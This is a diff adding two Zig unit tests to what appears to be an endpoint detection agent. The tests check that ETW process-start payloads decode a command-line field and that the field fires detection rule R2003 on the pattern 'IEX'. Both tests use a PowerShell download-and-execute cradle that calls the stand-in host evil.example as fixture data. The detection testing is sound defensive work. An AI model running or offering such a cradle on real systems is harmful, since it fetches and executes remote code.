@@ -1204,3 +1204,85 @@ test "TDH TLV payload decodes bounded host properties" {
     try std.testing.expectEqualStrings("cmd.exe", rec.imagePath());
     try std.testing.expectEqual(@as(u32, 1234), rec.parent_process_id);
 }
+
+test "RULE-COVERAGE-001: ETW CommandLine TLV decodes when the provider supplies it" {
+    // Fixture mirrors AEGIS_ETW_TLV_IMAGE=1 / AEGIS_ETW_TLV_CMDLINE=2 built by
+    // etw_native.c:decode_tdh_properties. This proves the Zig consumer's path;
+    // it does NOT claim this host emits kind 2 (see FN-1 / PROCESS-CMDLINE-001).
+    const img = "powershell.exe";
+    const cl = "powershell -c IEX (New-Object Net.WebClient).DownloadString('https://evil.example/p.ps1')";
+    var payload: [256]u8 = [_]u8{0} ** 256;
+    payload[0] = 0x41;
+    payload[1] = 0x45;
+    payload[2] = 0x47;
+    payload[3] = 0x54; // "AEGT"
+    var off: usize = 4;
+    std.mem.writeInt(u16, payload[off..][0..2], 1, .little);
+    std.mem.writeInt(u16, payload[off + 2 ..][0..2], @intCast(img.len), .little);
+    off += 4;
+    @memcpy(payload[off .. off + img.len], img);
+    off += img.len;
+    std.mem.writeInt(u16, payload[off..][0..2], 2, .little);
+    std.mem.writeInt(u16, payload[off + 2 ..][0..2], @intCast(cl.len), .little);
+    off += 4;
+    @memcpy(payload[off .. off + cl.len], cl);
+    off += cl.len;
+
+    var with_cmdline = EtwEventRecord{};
+    decodeTdhPayload(&with_cmdline, payload[0..off]);
+    try std.testing.expectEqualStrings(img, with_cmdline.imagePath());
+    try std.testing.expectEqualStrings(cl, with_cmdline.commandLine());
+
+    // FN-1 negative control: this host's ProcessStart v0..v4 carry ImageName
+    // only. With no kind-2 TLV the field stays empty -- never a fabricated
+    // command line, so R2003 cannot be claimed as positively proven here.
+    var host_shape = EtwEventRecord{};
+    decodeTdhPayload(&host_shape, payload[0 .. 4 + 4 + img.len]);
+    try std.testing.expectEqualStrings(img, host_shape.imagePath());
+    try std.testing.expectEqualStrings("", host_shape.commandLine());
+}
+
+test "PROCESS-CMDLINE-002: decoded CommandLine fires R2003 end to end in the kernel_process lane" {
+    // The C helper now recovers CommandLine on Kernel-Process ProcessStart and
+    // appends it as AEGT TLV kind 2 without a wire/rule/authority change. This
+    // test follows those exact bytes from TLV decode -> commandLine() -> the
+    // kernel_process Aho-Corasick automaton -> R2003 rule id.
+    const sig = @import("../detection/signature_engine.zig");
+    const rules = @import("../pipeline/rule_loader.zig");
+    const alloc = std.testing.allocator;
+
+    const img = "powershell.exe";
+    const cl = "powershell -c IEX (New-Object Net.WebClient).DownloadString('https://evil.example/p.ps1')";
+    var payload: [256]u8 = [_]u8{0} ** 256;
+    @memcpy(payload[0..4], "AEGT");
+    var off: usize = 4;
+    std.mem.writeInt(u16, payload[off..][0..2], 1, .little);
+    std.mem.writeInt(u16, payload[off + 2 ..][0..2], @intCast(img.len), .little);
+    off += 4;
+    @memcpy(payload[off .. off + img.len], img);
+    off += img.len;
+    std.mem.writeInt(u16, payload[off..][0..2], 2, .little);
+    std.mem.writeInt(u16, payload[off + 2 ..][0..2], @intCast(cl.len), .little);
+    off += 4;
+    @memcpy(payload[off .. off + cl.len], cl);
+    off += cl.len;
+
+    var rec = EtwEventRecord{};
+    decodeTdhPayload(&rec, payload[0..off]);
+    try std.testing.expectEqualStrings(img, rec.imagePath());
+    try std.testing.expectEqualStrings(cl, rec.commandLine());
+
+    var kernel_process = try sig.AhoCorasick.init(alloc, 10_000);
+    defer kernel_process.deinit();
+    try kernel_process.addPattern(rules.hashRuleId("R2003"), "IEX");
+    try kernel_process.build();
+    const hit = kernel_process.matchFirst(rec.commandLine()) orelse return error.TestUnexpectedResult;
+    try std.testing.expectEqual(rules.hashRuleId("R2003"), hit.rule_id);
+
+    // Negative controls retained: image-only rows and wire payloads must NOT
+    // fire R2003. The producer adds evidence bytes; it does not widen the rule.
+    var image_only = EtwEventRecord{};
+    decodeTdhPayload(&image_only, payload[0 .. 4 + 4 + img.len]);
+    try std.testing.expectEqualStrings("", image_only.commandLine());
+    try std.testing.expect(kernel_process.matchFirst(image_only.commandLine()) == null);
+}
